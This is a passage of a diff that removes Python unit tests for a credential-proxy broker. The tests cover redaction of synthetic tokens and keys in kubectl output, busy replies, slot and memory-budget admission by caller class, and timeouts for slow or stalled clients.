-        self.assertEqual((True, 124), (body["timedOut"], body["exitCode"]), body)
-        self.assert_cut_tokens_redacted(body, kept)
-        # The broker's timeout note comes after the cut and is kept whole.
-        self.assertIn("[credential-proxy] kubectl command timed out", body["stderr"])
-
-    def test_a_token_a_drain_stop_cuts_leaves_no_prefix_behind(self):
-        kept = 12
-        executor = CredentialProxyHandler.executor
-        self.kubectl_that(
-            f"printf 'token: {_REDACT_GITHUB_TOKEN[:kept]}'; printf 'warning: {_REDACT_GITHUB_TOKEN[:kept]}' >&2; "
-            "exec sleep 30"
-        )
-        timer = threading.Timer(1.0, executor.end_commands.set)
-        timer.start()
-        self.addCleanup(timer.cancel)
-        _, body = self.post_as(credential_proxy.CALLER_ROLE_SESSION)
-        self.assertEqual(credential_proxy.DRAINED_COMMAND_EXIT_CODE, body["exitCode"], body)
-        self.assert_cut_tokens_redacted(body, kept)
-        self.assertIn(credential_proxy.DRAINED_COMMAND_NOTE, body["stderr"])
-
-    def test_output_that_is_not_utf8_keeps_its_decoding_and_is_redacted(self):
-        self.kubectl_that(f"printf '\\xff\\xfe token {_REDACT_GITHUB_TOKEN}\\n'")
-        _, shell = self.post_as(credential_proxy.CALLER_ROLE_SHELL)
-        _, session = self.post_as(credential_proxy.CALLER_ROLE_SESSION)
-        self.assertEqual(f"\ufffd\ufffd token {_REDACT_GITHUB_TOKEN}\n", shell["stdout"])
-        self.assertEqual("\ufffd\ufffd token [REDACTED]\n", session["stdout"])
-        self.assertEqual(0, session["exitCode"])
-
-
-class ExecResponseRedactionTest(unittest.TestCase):
-    """`exec_response` and `redact_tool_output`, without a command behind them."""
-
-    def result(self, **fields):
-        values = dict(exit_code=0, stdout="", stderr="", duration_ms=1, truncated=False, timed_out=False)
-        values.update(fields)
-        return credential_proxy.ExecutionResult(**values)
-
-    def test_the_redacted_roles_are_the_profile_and_the_session(self):
-        self.assertEqual(
-            frozenset({credential_proxy.CALLER_ROLE_PROFILE, credential_proxy.CALLER_ROLE_SESSION}),
-            credential_proxy.REDACTED_OUTPUT_ROLES,
-        )
-
-    def test_a_stderr_cut_is_redacted_across_before_the_brokers_note(self):
-        # A kubectl timeout appends its note after the bound, so the cut sits
-        # inside stderr, not at its end.
-        cut = "error from server: " + _REDACT_GITHUB_TOKEN[:15]
-        note = "\n[credential-proxy] kubectl command timed out after 5s (ambient cluster target)\n"
-        result = self.result(exit_code=124, stderr=cut + note, truncated=True, stderr_cut_at=len(cut), timed_out=True)
-        response, redacted = credential_proxy.exec_response(result, credential_proxy.CALLER_ROLE_PROFILE)
-        self.assertEqual("error from server: [REDACTED]" + note, response["stderr"])
-        self.assertEqual((1, 124, True), (redacted, response["exitCode"], response["timedOut"]))
-        shell, redacted = credential_proxy.exec_response(result, credential_proxy.CALLER_ROLE_SHELL)
-        self.assertEqual((cut + note, 0), (shell["stderr"], redacted))
-
-    def test_a_timed_out_stdout_is_redacted_across_its_end(self):
-        # A timeout kills the command mid-write: its stdout's end is a cut even
-        # when the cap was not reached and no explicit offset was recorded.
-        cut = "token: " + _REDACT_GITHUB_TOKEN[:12]
-        result = self.result(exit_code=124, stdout=cut, timed_out=True)
-        response, redacted = credential_proxy.exec_response(result, credential_proxy.CALLER_ROLE_SESSION)
-        self.assertEqual(("token: [REDACTED]", 1), (response["stdout"], redacted))
-        explicit = self.result(exit_code=124, stdout=cut, timed_out=True, stdout_cut_at=len(cut))
-        self.assertEqual("token: [REDACTED]", credential_proxy.exec_response(explicit, credential_proxy.CALLER_ROLE_SESSION)[0]["stdout"])
-
-    def test_a_private_key_the_cap_cut_goes_from_its_begin_line_to_the_cut(self):
-        # The cut took its END line; the key body past the 16 KiB span goes too.
-        cut = "tls.key: -----BEGIN PRIVATE KEY-----\n" + "MIIEsyntheticCutKeyBody0123\n" * 1000
-        result = self.result(stdout=cut, truncated=True, stdout_truncated=True)
-        response, redacted = credential_proxy.exec_response(result, credential_proxy.CALLER_ROLE_PROFILE)
-        self.assertEqual(("tls.key: [REDACTED]", 1), (response["stdout"], redacted))
-
-    def test_an_uncut_stream_keeps_a_short_shape_lookalike_at_its_end(self):
-        # The cut-tail pass runs only where the cap cut: a whole output ending
-        # in `sk-short` is not a token cut short.
-        text = "flag: sk-short"
-        response, redacted = credential_proxy.exec_response(self.result(stdout=text), credential_proxy.CALLER_ROLE_SESSION)
-        self.assertEqual((text, 0), (response["stdout"], redacted))
-
-    def test_the_reply_keys_are_the_same_for_every_role(self):
-        result = self.result(stdout="ok", kubeconfig="apiVersion: v1\n")
-        keys = {
-            role: sorted(credential_proxy.exec_response(result, role)[0])
-            for role in (credential_proxy.CALLER_ROLE_SHELL, credential_proxy.CALLER_ROLE_PROFILE,
-                         credential_proxy.CALLER_ROLE_SESSION, credential_proxy.CALLER_ROLE_SCOPE)
-        }
-        self.assertEqual(1, len({tuple(value) for value in keys.values()}), keys)
-
-
-class ExecRouteCapacityTest(unittest.TestCase):
-    """The concurrency cap and the caller watch as the agent meets them: over /v1/exec."""
-
-    def setUp(self):
-        self.temp_dir = tempfile.TemporaryDirectory()
-        self.addCleanup(self.temp_dir.cleanup)
-        policy_path = Path(self.temp_dir.name) / "policy.json"
-        policy_path.write_text(
-            json.dumps({"blockedMessage": "blocked", "rules": []}), encoding="utf-8"
-        )
-        CredentialProxyHandler.policy = Policy.load(str(policy_path))
-        CredentialProxyHandler.executor = CommandExecutor(
-            timeout_seconds=5,
-            max_output_bytes=4096,
-            state_dir=str(Path(self.temp_dir.name) / "state"),
-            scoped_pool=None,
-        )
-        stub_dir = Path(self.temp_dir.name) / "bin"
-        stub_dir.mkdir()
-        stub = stub_dir / "kubectl"
-        stub.write_text("#!/bin/bash\necho pods\n", encoding="utf-8")
-        stub.chmod(0o755)
-        CredentialProxyHandler.executor.executables["kubectl"] = str(stub)
-        CredentialProxyHandler.max_request_bytes = 65536
-        self.server = ThreadingHTTPServer(("127.0.0.1", 0), CredentialProxyHandler)
-        threading.Thread(target=self.server.serve_forever, daemon=True).start()
-        self.addCleanup(self.server.server_close)
-        self.addCleanup(self.server.shutdown)
-
-    def post(self, payload, path="/v1/exec"):
-        request = urllib.request.Request(
-            f"http://127.0.0.1:{self.server.server_port}{path}",
-            data=json.dumps(payload).encode("utf-8"),
-            headers={"Content-Type": "application/json"},
-            method="POST",
-        )
-        try:
-            with urllib.request.urlopen(request) as response:
-                return response.status, json.loads(response.read())
-        except urllib.error.HTTPError as error:
-            return error.code, json.loads(error.read())
-
-    def assert_slot_released(self, executor):
-        """The slot goes once the response is written, and the client can read
-        that response a moment before the handler thread leaves the `with`;
-        wait for the release rather than race it."""
-        deadline = time.monotonic() + 5
-        while executor.slots_in_use and time.monotonic() < deadline:
-            time.sleep(0.01)
-        self.assertEqual(0, executor.slots_in_use)
-
-    @staticmethod
-    @contextlib.contextmanager
-    def no_slot_free(caller=None, klass=None):
-        """What `request_slot` does when every slot stays busy for the wait."""
-        raise credential_proxy.CommandSlotUnavailable("limit of 8 concurrent commands and this request waited 60s without reaching a free slot")
-        yield  # pragma: no cover -- makes this a generator, as a context manager needs
-
-    def test_a_vcs_verb_at_the_cap_answers_the_same_503(self):
-        # The slot is the request's, taken by the route before the verb runs,
-        # so a broker at its cap has to read as busy there too, not as a fault.
-        with (
-            mock.patch.object(CredentialProxyHandler, "vcs", object(), create=True),
-            mock.patch.object(
-                credential_proxy.vcs_broker,
-                "route_table",
-                return_value={"probe": lambda payload: {"ok": True}},
-            ),
-            mock.patch.object(CredentialProxyHandler.executor, "request_slot", self.no_slot_free),
-        ):
-            status, body = self.post({}, path="/v1/vcs/probe")
-
-        self.assertEqual(503, status)
-        self.assertEqual("CREDENTIAL_PROXY_BUSY", body["code"])
-        self.assertEqual(credential_proxy.ADMISSION_BOUND_OTHER, body["bound"])
-        self.assertIn("limit of 8 concurrent commands and this request waited 60s without reaching a free slot", body["error"])
-
-    def test_the_vcs_route_holds_its_slot_until_the_response_is_written(self):
-        # The route that runs the largest children the broker forks -- git
-        # clone and fetch -- is bounded the same way the exec route is: the
-        # slot is held through the verb and through the write of its answer.
-        seen = []
-        executor = CredentialProxyHandler.executor
-        original = CredentialProxyHandler._json
-
-        def verb(payload):
-            seen.append(("verb", executor.slots_in_use))
-            return {"ok": True}
-
-        def recording(handler, status, payload):
-            seen.append(("write", executor.slots_in_use))
-            return original(handler, status, payload)
-
-        with (
-            mock.patch.object(CredentialProxyHandler, "vcs", object(), create=True),
-            mock.patch.object(
-                credential_proxy.vcs_broker, "route_table", return_value={"probe": verb}
-            ),
-            # About the slot, not the managed-repository gate the stand-in
-            # broker has no registry for.
-            mock.patch.object(
-                credential_proxy.vcs_broker, "UNGATED_VERBS", frozenset({"probe"})
-            ),
-            mock.patch.object(CredentialProxyHandler, "_json", recording),
-        ):
-            status, body = self.post({}, path="/v1/vcs/probe")
-
-        self.assertEqual(200, status)
-        self.assertEqual({"ok": True}, body)
-        self.assertEqual([("verb", 1), ("write", 1)], seen)
-        self.assert_slot_released(executor)
-
-    def raw_request(self, target, body, content_length=None):
-        """Send one HTTP request on a raw socket and return the socket unread.
-
-        For the callers the route tests cannot make with urllib: one that never
-        reads its response, one that never finishes sending its body.
-        """
-        sock = socket.create_connection(("127.0.0.1", self.server.server_port))
-        self.addCleanup(sock.close)
-        length = len(body) if content_length is None else content_length
-        sock.sendall(
-            f"POST {target} HTTP/1.0\r\nContent-Type: application/json\r\n"
-            f"Content-Length: {length}\r\n\r\n".encode("ascii")
-            + body
-        )
-        return sock
-
-    def test_a_caller_that_stops_reading_is_given_up_on_and_its_slot_freed(self):
-        # The slot is held through the write, so a caller that never reads a
-        # body larger than the socket buffers would otherwise keep it forever.
-        executor = CredentialProxyHandler.executor
-        stub = Path(executor.executables["kubectl"])
-        stub.write_text("#!/bin/bash\nhead -c 16777216 /dev/zero | tr '\\0' a\n", encoding="utf-8")
-        with (
-            mock.patch.object(executor, "max_output_bytes", 16 << 20),
-            mock.patch.object(credential_proxy, "RESPONSE_WRITE_TIMEOUT_SECONDS", 1),
-            self.assertLogs(credential_proxy.LOGGER, level="WARNING") as logs,
-        ):
-            self.raw_request("/v1/exec", json.dumps({"argv": ["kubectl", "get", "pods"]}).encode())
-            deadline = time.monotonic() + 10
-            while not any("response not delivered" in line for line in logs.output):
-                if time.monotonic() > deadline:
-                    self.fail("the write to a caller that never reads was not given up on")
-                time.sleep(0.1)
-
-        self.assert_slot_released(executor)
-
-    def test_a_caller_that_stalls_mid_body_on_the_vcs_route_frees_its_slot(self):
-        # The vcs body is read inside the slot, so a caller that announces a
-        # body and stops sending would keep a slot with nothing running in it;
-        # a stalled peer is no hang-up, so a deadline is what ends it.
-        executor = CredentialProxyHandler.executor
-        with (
-            mock.patch.object(CredentialProxyHandler, "vcs", object(), create=True),
-            mock.patch.object(
-                credential_proxy.vcs_broker,
-                "route_table",
-                return_value={"probe": lambda payload: {"ok": True}},
-            ),
-            mock.patch.object(credential_proxy, "REQUEST_READ_TIMEOUT_SECONDS", 1),
-            self.assertLogs(credential_proxy.LOGGER, level="WARNING") as logs,
-        ):
-            self.raw_request("/v1/vcs/probe", b'{"partial": ', content_length=1000)
-            deadline = time.monotonic() + 10
-            while not any("request body not received" in line for line in logs.output):
-                if time.monotonic() > deadline:
-                    self.fail("the stalled body was not given up on")
-                time.sleep(0.1)
-
-        self.assert_slot_released(executor)
-
-    def test_a_body_that_trickles_in_is_given_up_on_at_the_deadline(self):
-        # A socket timeout bounds one recv, so a byte every so often would
-        # keep a full stall from ever showing; the whole body has to arrive
-        # within one deadline, however it is paced.
-        executor = CredentialProxyHandler.executor
-        stop = threading.Event()
-        self.addCleanup(stop.set)
-
-        def trickle(sock):
-            # A byte well inside the per-recv window, for as long as the test
-            # runs; the deadline, not the gaps, has to end the read.
-            while not stop.is_set():
-                try:
-                    sock.sendall(b" ")
-                except OSError:
-                    return
-                stop.wait(0.3)
-
-        with (
-            mock.patch.object(CredentialProxyHandler, "vcs", object(), create=True),
-            mock.patch.object(
-                credential_proxy.vcs_broker,
-                "route_table",
-                return_value={"probe": lambda payload: {"ok": True}},
-            ),
-            mock.patch.object(credential_proxy, "REQUEST_READ_TIMEOUT_SECONDS", 1),
-            self.assertLogs(credential_proxy.LOGGER, level="WARNING") as logs,
-        ):
-            sock = self.raw_request("/v1/vcs/probe", b"{", content_length=1000)
-            threading.Thread(target=trickle, args=(sock,), daemon=True).start()
-            started = time.monotonic()
-            deadline = time.monotonic() + 10
-            while not any("request body not received" in line for line in logs.output):
-                if time.monotonic() > deadline:
-                    self.fail("the trickling body was never given up on")
-                time.sleep(0.1)
-            elapsed = time.monotonic() - started
-        stop.set()
-
-        # Given up on at about the deadline, not after the whole body's worth of gaps.
-        self.assertLess(elapsed, 4)
-        self.assert_slot_released(executor)
-
-    def test_a_caller_that_hangs_up_while_queued_is_logged_by_the_route(self):
-        # The executor-level test proves the refusal; this one proves the exec
-        # route turns it into its log line and starts nothing. Over a Unix
-        # socket, as in production: on the TCP listener the other tests use, a
-        # closed peer reports no POLLHUP, and the route runs unwatched there
-        # by design.
-        executor = CredentialProxyHandler.executor
-        single = CommandExecutor(
-            timeout_seconds=5,
-            max_output_bytes=4096,
-            state_dir=str(Path(self.temp_dir.name) / "single"),
-            scoped_pool=None,
-            max_concurrent_commands=1,
-        )
-        single.executables["kubectl"] = executor.executables["kubectl"]
-        socket_path = Path(self.temp_dir.name) / "broker.sock"
-        unix_server = credential_proxy.ThreadingUnixHTTPServer(
-            str(socket_path), CredentialProxyHandler
-        )
-        threading.Thread(target=unix_server.serve_forever, daemon=True).start()
-        self.addCleanup(unix_server.server_close)
-        self.addCleanup(unix_server.shutdown)
-        held = threading.Event()
-        release = threading.Event()
-
-        def hold():
-            with single.request_slot():
-                held.set()
-                release.wait(10)
-
-        holder = threading.Thread(target=hold)
-        holder.start()
-        self.addCleanup(holder.join)
-        self.addCleanup(release.set)
-        self.assertTrue(held.wait(5))
-        with (
-            mock.patch.object(CredentialProxyHandler, "executor", single),
-            self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs,
-        ):
-            body = json.dumps({"argv": ["kubectl", "get", "pods"]}).encode()
-            sock = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
-            sock.connect(str(socket_path))
-            sock.sendall(
-                b"POST /v1/exec HTTP/1.0\r\nContent-Type: application/json\r\n"
-                + f"Content-Length: {len(body)}\r\n\r\n".encode("ascii")
-                + body
-            )
-            time.sleep(0.3)
-            sock.close()
-            deadline = time.monotonic() + 10
-            while not any("while queued for a slot" in line for line in logs.output):
-                if time.monotonic() > deadline:
-                    self.fail("the route never logged the queued hang-up")
-                time.sleep(0.1)
-        release.set()
-        holder.join()
-
-        self.assertEqual(0, single.queued_requests)
-        self.assertEqual(0, single.slots_in_use)
-
-    def test_a_broker_at_its_cap_answers_503_with_a_reason_the_shim_prints(self):
-        # `error` is the key the shim prints for a non-policy failure, so the
-        # agent reads why rather than a bare exit 1 -- and `code` lets a caller
-        # tell "busy, retry" from a fault.
-        with mock.patch.object(
-            CredentialProxyHandler.executor, "request_slot", self.no_slot_free
-        ):
-            status, body = self.post({"argv": ["kubectl", "get", "pods"]})
-
-        self.assertEqual(503, status)
-        self.assertEqual("CREDENTIAL_PROXY_BUSY", body["code"])
-        self.assertIn("limit of 8 concurrent commands and this request waited 60s without reaching a free slot", body["error"])
-        # `bound` is what the shim reads to decide whether to retry; one raised
-        # without a bound is `other`, which it does not retry.
-        self.assertEqual(credential_proxy.ADMISSION_BOUND_OTHER, body["bound"])
-
-    def test_a_slot_refusal_names_its_bound_in_the_busy_reply(self):
-        @contextlib.contextmanager
-        def slots_full(caller=None, klass=None):
-            raise credential_proxy.CommandSlotUnavailable(
-                "limit of 8 concurrent commands and this request waited 60s without reaching a free slot",
-                bound=credential_proxy.ADMISSION_BOUND_SLOT,
-            )
-            yield  # pragma: no cover -- makes this a generator, as a context manager needs
-
-        with mock.patch.object(CredentialProxyHandler.executor, "request_slot", slots_full):
-            status, body = self.post({"argv": ["kubectl", "get", "pods"]})
-
-        self.assertEqual(503, status)
-        self.assertEqual("CREDENTIAL_PROXY_BUSY", body["code"])
-        self.assertEqual(credential_proxy.ADMISSION_BOUND_SLOT, body[credential_proxy.BUSY_BOUND_KEY])
-        self.assertIn(body["bound"], credential_proxy_client.RETRYABLE_BUSY_BOUNDS)
-
-    def test_a_caller_that_hangs_up_while_queued_is_logged_with_what_it_waited_for(self):
-        # The exec route's abandon line carries the hang-up's own text, as
-        # the vcs and refresh routes' do, so it names the memory budget when
-        # that is what held the request rather than always saying "a slot".
-        why = "the caller disconnected while queued for the memory budget"
-
-        @contextlib.contextmanager
-        def gone(caller=None, klass=None):
-            raise credential_proxy.CallerHungUp(why)
-            yield  # pragma: no cover -- makes this a generator, as a context manager needs
-
-        with (
-            mock.patch.object(CredentialProxyHandler.executor, "request_slot", gone),
-            self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs,
-        ):
-            connection = http.client.HTTPConnection("127.0.0.1", self.server.server_port)
-            self.addCleanup(connection.close)
-            connection.request(
-                "POST",
-                "/v1/exec",
-                body=json.dumps({"argv": ["kubectl", "get", "pods"]}),
-                headers={"Content-Type": "application/json"},
-            )
-            # The route writes nothing for a caller that has gone.
-            with self.assertRaises((http.client.HTTPException, ConnectionError)):
-                connection.getresponse()
-        self.assertTrue(
-            any(
-                "command abandoned request_id=" in line
-                and why + "; the command was not started" in line
-                for line in logs.output
-            ),
-            logs.output,
-        )
-
-    def test_the_exec_route_holds_its_slot_until_the_response_is_written(self):
-        # The slot covers the response as well as the command: released when
-        # the command exits, a slow reader keeps its body alive while the next
-        # command holds the slot, and the bodies in memory number the callers
-        # rather than the cap.
-        seen = []
-        original = CredentialProxyHandler._json
-
-        def recording(handler, status, payload):
-            seen.append(CredentialProxyHandler.executor.slots_in_use)
-            return original(handler, status, payload)
-
-        with mock.patch.object(CredentialProxyHandler, "_json", recording):
-            status, _ = self.post({"argv": ["kubectl", "get", "pods"]})
-
-        self.assertEqual(200, status)
-        self.assertEqual([1], seen)
-        self.assert_slot_released(CredentialProxyHandler.executor)
-
-    def test_a_replacement_character_is_three_bytes_on_the_wire(self):
-        # ASCII-escaped JSON writes `\ufffd`, six bytes for one byte that was
-        # not UTF-8; the bound on the decoded text was sized for the three
-        # bytes of the character itself.
-        stub = Path(CredentialProxyHandler.executor.executables["kubectl"])
-        stub.write_text("#!/bin/bash\nprintf '\\377'\n", encoding="utf-8")
-        connection = http.client.HTTPConnection("127.0.0.1", self.server.server_port)
-        connection.request(
-            "POST",
-            "/v1/exec",
-            body=json.dumps({"argv": ["kubectl", "get", "pods"]}),
-            headers={"Content-Type": "application/json"},
-        )
-        response = connection.getresponse()
-        body = response.read()
-        connection.close()
-
-        self.assertEqual(200, response.status)
-        self.assertIn("\ufffd".encode("utf-8"), body)
-        self.assertNotIn(b"\\ufffd", body)
-        self.assertEqual("\ufffd", json.loads(body)["stdout"])
-
-    def test_the_exec_route_hands_its_connection_to_the_executor(self):
-        # The watch that ends an abandoned command needs the socket the request
-        # arrived on; the route is where it is known.
-        seen = []
-        original = CredentialProxyHandler.executor.execute
-
-        def recording(argv, **kwargs):
-            seen.append(kwargs.get("caller"))
-            return original(argv, **kwargs)
-
-        with mock.patch.object(CredentialProxyHandler.executor, "execute", recording):
-            status, body = self.post({"argv": ["kubectl", "get", "pods"]})
-
-        self.assertEqual(200, status)
-        self.assertEqual("pods\n", body["stdout"])
-        self.assertEqual(1, len(seen))
-        self.assertIsInstance(seen[0], socket.socket)
-
-
-class _Holder:
-    """A request admitted under `klass` on its own thread, held until released.
-
-    `admitted` is set once the request is in; `refused` holds the busy
-    exception if it was turned away instead."""
-
-    def __init__(self, executor, klass):
-        self.admitted = threading.Event()
-        self.release = threading.Event()
-        self.refused = None
-        self.thread = threading.Thread(target=self._run, args=(executor, klass), daemon=True)
-        self.thread.start()
-
-    def _run(self, executor, klass):
-        try:
-            with executor.request_slot(klass=klass):
-                self.admitted.set()
-                self.release.wait(10)
-        except credential_proxy.CommandSlotUnavailable as exc:
-            self.refused = exc
-
-    def done(self):
-        self.release.set()
-        self.thread.join(10)
-
-
-class _Reserver(_Holder):
-    """A slot-less child memory reservation (the forge refresh's kind), held on
-    its own thread until released."""
-
-    def _run(self, executor, klass):
-        try:
-            with executor.reserve_child_memory():
-                self.admitted.set()
-                self.release.wait(10)
-        except credential_proxy.CommandSlotUnavailable as exc:
-            self.refused = exc
-
-
-class ClassAdmissionTest(unittest.TestCase):
-    """Priority admission by class (credential-broker-exec-tier.md §4.2, §12)."""
-
-    I = credential_proxy.CLASS_INTERACTIVE
-    B = credential_proxy.CLASS_BACKGROUND
-
-    def setUp(self):
-        self.temp_dir = tempfile.TemporaryDirectory()
-        self.addCleanup(self.temp_dir.cleanup)
-        self.holders = []
-        self.addCleanup(self._release_all)
-        patcher = mock.patch.object(credential_proxy, "COMMAND_SLOT_WAIT_SECONDS", 0.6)
-        patcher.start()
-        self.addCleanup(patcher.stop)
-
-    def _release_all(self):
-        for holder in self.holders:
-            holder.done()
-
-    def executor(self, memory_limit_bytes=None, metrics=None):
-        return CommandExecutor(
-            timeout_seconds=5,
-            max_output_bytes=1024,
-            state_dir=self.temp_dir.name,
-            scoped_pool=None,
-            max_concurrent_commands=8,
-            memory_limit_bytes=memory_limit_bytes,
-            metrics=metrics,
-        )
-
-    def budgeted(self, admits, metrics=None):
-        per_request = credential_proxy.REQUEST_CHILD_MEMORY_RESERVE_BYTES + credential_proxy.OUTPUT_COPIES_PER_COMMAND * 1024
-        limit = (
-            credential_proxy.BROKER_RESIDENT_RESERVE_BYTES
-            + admits * per_request
-        )
-        with mock.patch.object(credential_proxy, "BUDGET_MINIMUM_ADMITTED_REQUESTS", min(admits, 2)):
-            executor = self.executor(memory_limit_bytes=limit, metrics=metrics)
-        self.assertEqual(admits, executor.admitted_requests())
-        return executor
-
-    def hold(self, executor, klass, count=1):
-        made = []
-        for _ in range(count):
-            holder = _Holder(executor, klass)
-            self.holders.append(holder)
-            self.assertTrue(holder.admitted.wait(5), f"a {klass} request was not admitted")
-            made.append(holder)
-        return made
-
-    def queue(self, executor, klass):
-        holder = _Holder(executor, klass)
-        self.holders.append(holder)
-        return holder
-
-    def wait_queued(self, executor, count):
-        deadline = time.monotonic() + 5
-        while executor.queued_requests < count and time.monotonic() < deadline:
-            time.sleep(0.01)
-        self.assertEqual(count, executor.queued_requests)
-
-    def test_the_class_comes_from_the_role(self):
-        for role, want in (
-            (credential_proxy.CALLER_ROLE_PROFILE, self.B),
-            (credential_proxy.CALLER_ROLE_SCOPE, self.B),
-            (credential_proxy.CALLER_ROLE_SESSION, self.I),
-            (credential_proxy.CALLER_ROLE_SHELL, self.I),
-            (credential_proxy.CALLER_ROLE_MCP, self.I),
-            ("", self.I),
-        ):
-            with self.subTest(role=role):
-                self.assertEqual(want, credential_proxy.admission_class(role))
-
-    def test_the_caps(self):
-        executor = self.executor()
-        self.assertEqual((7, 6), (executor.class_cap(self.I), executor.class_cap(self.B)))
-        budgeted = self.budgeted(4)
-        self.assertEqual((3, 2), (budgeted.class_cap(self.I), budgeted.class_cap(self.B)))
-        tiny = self.budgeted(2)
-        # Never below one: a pod too small to reserve still serves both classes.
-        self.assertEqual((1, 1), (tiny.class_cap(self.I), tiny.class_cap(self.B)))
-
-    def test_a_full_background_share_leaves_the_reserve_to_interactive_work(self):
-        executor = self.executor()
-        self.hold(executor, self.B, 6)
-        late = self.queue(executor, self.B)
-        self.wait_queued(executor, 1)  # held by the background share before the reserve fills
-        self.hold(executor, self.I, 2)  # the reserve, admitted at once
-        late.thread.join(5)
-        self.assertIsNotNone(late.refused)
-        self.assertEqual(credential_proxy.ADMISSION_BOUND_BACKGROUND, late.refused.bound)
-        self.assertEqual(self.B, late.refused.klass)
-        self.assertIn("for interactive work", str(late.refused))
-        self.assertIn(credential_proxy.ADMISSION_BOUND_BACKGROUND, credential_proxy.ADMISSION_BOUNDS)
-
-    def test_interactive_work_leaves_one_admission_to_background_work(self):
-        executor = self.executor()
-        self.hold(executor, self.I, 7)
-        late = self.queue(executor, self.I)
-        self.wait_queued(executor, 1)
-        self.hold(executor, self.B)  # passes the capped interactive request
-        late.thread.join(5)
-        self.assertIsNotNone(late.refused)
-
-    def test_an_interactive_request_at_its_cap_is_refused_as_a_slot_with_its_own_reason(self):
-        for executor in (self.executor(), self.budgeted(4)):
-            with self.subTest(admitted=executor.admitted_requests()):
-                self.hold(executor, self.I, executor.class_cap(self.I))
-                late = self.queue(executor, self.I)
-                late.thread.join(5)
-                self.assertEqual(credential_proxy.ADMISSION_BOUND_SLOT, late.refused.bound)
-                self.assertIn("for background work", str(late.refused))
-                self.assertNotIn("memory budget", str(late.refused))
-                self._release_all()
-
-    def test_an_interactive_request_goes_ahead_of_queued_background_ones(self):
-        executor = self.executor()
-        background = self.hold(executor, self.B, 6)
-        self.hold(executor, self.I, 2)
-        waiting_background = self.queue(executor, self.B)
-        self.wait_queued(executor, 1)
-        waiting_interactive = self.queue(executor, self.I)
-        self.wait_queued(executor, 2)
-        background[0].done()  # one slot, and room under the background cap
-        self.assertTrue(waiting_interactive.admitted.wait(5))
-        self.assertFalse(waiting_background.admitted.is_set())
-
-    def test_arrival_order_holds_inside_a_class(self):
-        executor = self.executor()
-        held = self.hold(executor, self.I, 7)
-        first = self.queue(executor, self.I)
-        self.wait_queued(executor, 1)
-        second = self.queue(executor, self.I)
-        self.wait_queued(executor, 2)
-        held[0].done()
-        self.assertTrue(first.admitted.wait(5))
-        self.assertFalse(second.admitted.is_set())
-
-    def test_the_reserve_is_budget_room_as_well_as_slots(self):
-        # The budget admits 4 and binds before the 8 slots: B = 2, I = 3.
-        # Background work takes its two, and the budget's last two admissions
-        # stay free for interactive work although slots are free too.
-        executor = self.budgeted(4)
-        self.hold(executor, self.B, 2)
-        late = self.queue(executor, self.B)
-        late.thread.join(5)
-        self.assertEqual(credential_proxy.ADMISSION_BOUND_BACKGROUND, late.refused.bound)
-        self.hold(executor, self.I, 2)
-
-    def test_running_interactive_work_uses_its_own_reserve(self):
-        # Interactive work already running counts against the reserve, not
-        # against the background share: with one interactive request in, two
-        # background requests still fit (1 + 2 + the reserve's unused 1 = 4).
-        executor = self.budgeted(4)
-        self.hold(executor, self.I)
-        self.hold(executor, self.B, 2)
-        self.hold(executor, self.I)
-
-    def test_with_the_budget_on_interactive_work_still_leaves_one_admission_to_background(self):
-        executor = self.budgeted(4)
-        self.hold(executor, self.I, 3)
-        self.hold(executor, self.B)
-
-    def test_a_freed_admission_goes_to_interactive_work_first(self):
-        # The background request queued first is under its cap, but an
-        # interactive request queued behind it takes the admission that frees.
-        executor = self.executor()
-        held = self.hold(executor, self.I, 3)
-        self.hold(executor, self.B, 5)
-        waiting_background = self.queue(executor, self.B)
-        self.wait_queued(executor, 1)
-        waiting_interactive = self.queue(executor, self.I)
-        self.wait_queued(executor, 2)
-        held[0].done()
-        self.assertTrue(waiting_interactive.admitted.wait(5))
-        self.assertFalse(waiting_background.admitted.is_set())
-
-    def test_the_reserve_holds_budget_room_a_slot_less_reservation_would_take(self):
-        # The budget admits 4 (B = 2). A forge refresh's slot-less reservation
-        # takes budget but no slot and no class share. The first background
-        # request still leaves the reserve's two admissions; a second is under
-        # its cap of two and fits the budget, but would leave room for one.
-        executor = self.budgeted(4)
-        reserver = _Reserver(executor, self.I)
-        self.holders.append(reserver)
-        self.assertTrue(reserver.admitted.wait(5))
-        self.hold(executor, self.B)
-        late = self.queue(executor, self.B)
-        late.thread.join(5)
-        self.assertEqual(credential_proxy.ADMISSION_BOUND_BACKGROUND, late.refused.bound)
-
-    def test_a_slot_less_reservation_passes_a_request_its_class_cap_holds(self):
-        # With the budget on, the interactive cap full and a slot free, an
-        # interactive request queues on its cap; a forge refresh's reservation
-        # behind it takes no slot and is admitted past it.
-        executor = self.executor(
-            memory_limit_bytes=credential_proxy.BROKER_RESIDENT_RESERVE_BYTES
-            + 9 * (credential_proxy.REQUEST_CHILD_MEMORY_RESERVE_BYTES + credential_proxy.OUTPUT_COPIES_PER_COMMAND * 1024)
-        )
-        self.assertEqual(8, executor.admitted_requests())
-        self.hold(executor, self.I, 7)
-        capped = self.queue(executor, self.I)
-        self.wait_queued(executor, 1)
-        reserver = _Reserver(executor, self.I)
-        self.holders.append(reserver)
-        self.assertTrue(reserver.admitted.wait(5))
-        self.assertFalse(capped.admitted.is_set())
-
-    def test_one_class_alone_keeps_todays_order(self):
-        executor = self.executor()
-        held = self.hold(executor, self.B, 6)
-        queued = [self.queue(executor, self.B) for _ in range(2)]
-        self.wait_queued(executor, 2)
-        held[0].done()
-        self.assertTrue(queued[0].admitted.wait(5))
-        self.assertFalse(queued[1].admitted.is_set())
-
-    def test_a_background_child_runs_at_the_background_nice_value(self):
-        executor = self.executor()
-        stub_dir = Path(self.temp_dir.name) / "bin"
-        stub_dir.mkdir()
-        stub = stub_dir / "kubectl"
-        stub.write_text("#!/bin/bash\necho ok\n", encoding="utf-8")
-        stub.chmod(0o755)
-        executor.executables["kubectl"] = str(stub)
-        for klass, lowered in ((self.B, True), (self.I, False)):
-            with self.subTest(klass=klass):
-                with mock.patch.object(credential_proxy.os, "setpriority") as setpriority:
-                    with executor.request_slot(klass=klass):
-                        result = executor.execute(["kubectl", "version"])
-                self.assertEqual(0, result.exit_code)
-                if lowered:
-                    setpriority.assert_called_once()
-                    which, _pid, value = setpriority.call_args.args
-                    self.assertEqual((credential_proxy.os.PRIO_PGRP, credential_proxy.BACKGROUND_NICE), (which, value))
-                else:
-                    setpriority.assert_not_called()
-
-    def test_a_child_already_gone_is_no_fault(self):
